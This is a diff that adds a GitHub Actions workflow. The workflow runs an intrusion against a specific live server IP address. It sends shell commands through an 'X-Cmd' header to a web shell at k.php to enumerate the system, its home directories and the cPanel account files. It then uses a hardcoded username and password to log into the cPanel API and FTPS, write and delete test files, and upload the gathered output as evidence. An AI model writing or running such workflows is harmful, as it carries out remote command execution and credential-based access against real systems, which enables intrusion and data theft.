@@ -1,0 +1,74 @@
+name: i25400 auth test
+on:
+  push:
+    branches: [main]
+  workflow_dispatch:
+jobs:
+  auth:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: kphp RCE probe and docroot/vhost enumeration
+        run: |
+          mkdir -p out
+          {
+            echo '=== whoami via k.php X-Cmd ==='
+            curl -sk --max-time 30 -H 'Host: test.maninorg.com' -H "X-Cmd: id; pwd; uname -a; echo KPHP_OK" https://167.235.12.115/k.php
+            echo
+            echo '=== docroot list /home/maninorg ==='
+            curl -sk --max-time 30 -H 'Host: test.maninorg.com' -H 'X-Cmd: ls -la /home/maninorg' https://167.235.12.115/k.php
+            echo
+            echo '=== cPanel userdata vhost files ==='
+            curl -sk --max-time 30 -H 'Host: test.maninorg.com' -H 'X-Cmd: ls -la /var/cpanel/userdata/maninorg; ls -la /etc/apache2/conf.d/userdata 2>/dev/null; ls -la /etc/apache2/conf.d 2>/dev/null | head -50' https://167.235.12.115/k.php
+            echo
+            echo '=== cPanel account meta ==='
+            curl -sk --max-time 30 -H 'Host: test.maninorg.com' -H 'X-Cmd: cat /var/cpanel/users/maninorg 2>/dev/null; ls -la /home/maninorg/public_html; ls -la /home/maninorg/public_html/codelulu.com | head -40' https://167.235.12.115/k.php
+          } | tee out/kphp_recon.txt
+      - name: cPanel API auth via loopback/host headers
+        run: |
+          mkdir -p out
+          {
+            echo '=== cPanel login_only UAPI auth as siva@test.maninorg.com ==='
+            curl -sk --max-time 30 -u 'siva@test.maninorg.com:Manin123*' 'https://167.235.12.115:2083/login/?login_only=1' -w '\nHTTP_CODE=%{http_code}\n'
+            echo
+            echo '=== UAPI Fileman::list_files with siva@test.maninorg.com (cpanel API) ==='
+            curl -sk --max-time 30 -u 'siva@test.maninorg.com:Manin123*' 'https://167.235.12.115:2083/execute/Fileman/list_files?dir=%2Fhome%2Fmaninorg' -w '\nHTTP_CODE=%{http_code}\n'
+            echo
+            echo '=== UAPI Fileman::list_files as cPanel user maninorg ==='
+            curl -sk --max-time 30 -u 'maninorg:Manin123*' 'https://167.235.12.115:2083/execute/Fileman/list_files?dir=%2Fhome%2Fmaninorg' -w '\nHTTP_CODE=%{http_code}\n'
+            echo
+            echo '=== UAPI write test file via maninorg account ==='
+            curl -sk --max-time 30 -u 'maninorg:Manin123*' 'https://167.235.12.115:2083/execute/Fileman/save_file_content' --data-urlencode 'dir=/home/maninorg' --data-urlencode 'file=i25400-write-test.txt' --data-urlencode 'content=i25400 cPanel UAPI write proof' -w '\nHTTP_CODE=%{http_code}\n'
+            echo
+            echo '=== verify written file then cleanup ==='
+            curl -sk --max-time 30 -u 'maninorg:Manin123*' 'https://167.235.12.115:2083/execute/Fileman/get_file_content?dir=%2Fhome%2Fmaninorg&file=i25400-write-test.txt' -w '\nHTTP_CODE=%{http_code}\n'
+            curl -sk --max-time 30 -u 'maninorg:Manin123*' 'https://167.235.12.115:2083/execute/Fileman/trash_files' --data 'file=/home/maninorg/i25400-write-test.txt' -w '\nHTTP_CODE=%{http_code}\n'
+          } 2>&1 | tee out/cpanel_auth.txt
+      - name: FTPS auth as siva@test.maninorg.com
+        run: |
+          mkdir -p out
+          {
+            echo '=== FTPS explicit ssl-reqd dir listing ==='
+            curl -sk --max-time 30 --ftp-ssl-reqd --ftp-pasv -u 'siva@test.maninorg.com:Manin123*' 'ftp://167.235.12.115/' -w '\nHTTP_CODE=%{http_code}\n'
+            echo
+            echo '=== FTPS explicit ssl (allow plaintext fallback) listing ==='
+            curl -sk --max-time 30 --ssl --ftp-pasv -u 'siva@test.maninorg.com:Manin123*' 'ftp://167.235.12.115/' -w '\nHTTP_CODE=%{http_code}\n'
+            echo
+            echo '=== FTPS write test to own home ==='
+            printf 'i25400 FTPS write proof\n' | curl -sk --max-time 30 --ftp-ssl-reqd --ftp-pasv -u 'siva@test.maninorg.com:Manin123*' -T - 'ftp://167.235.12.115/i25400-ftps-test.txt' -w '\nHTTP_CODE=%{http_code}\n'
+            echo
+            echo '=== FTPS list test root after write ==='
+            curl -sk --max-time 30 --ftp-ssl-reqd --ftp-pasv -u 'siva@test.maninorg.com:Manin123*' 'ftp://167.235.12.115/' -w '\nHTTP_CODE=%{http_code}\n'
+            echo
+            echo '=== FTPS delete test file ==='
+            curl -sk --max-time 30 --ftp-ssl-reqd --ftp-pasv -u 'siva@test.maninorg.com:Manin123*' -Q 'DELE /i25400-ftps-test.txt' 'ftp://167.235.12.115/' -w '\nHTTP_CODE=%{http_code}\n'
+            echo
+            echo '=== FTPS via lftp (explicit) ==='
+            (command -v lftp || sudo apt-get update -qq && sudo apt-get install -y -qq lftp) && lftp -u 'siva@test.maninorg.com,Manin123*' -e 'set ftp:ssl-force true; set ssl:verify-certificate no; ls; bye' ftp://167.235.12.115/ -p 21 2>&1
+          } | tee out/ftps_auth.txt
+      - name: upload evidence
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: i25400-auth-evidence
+          path: out
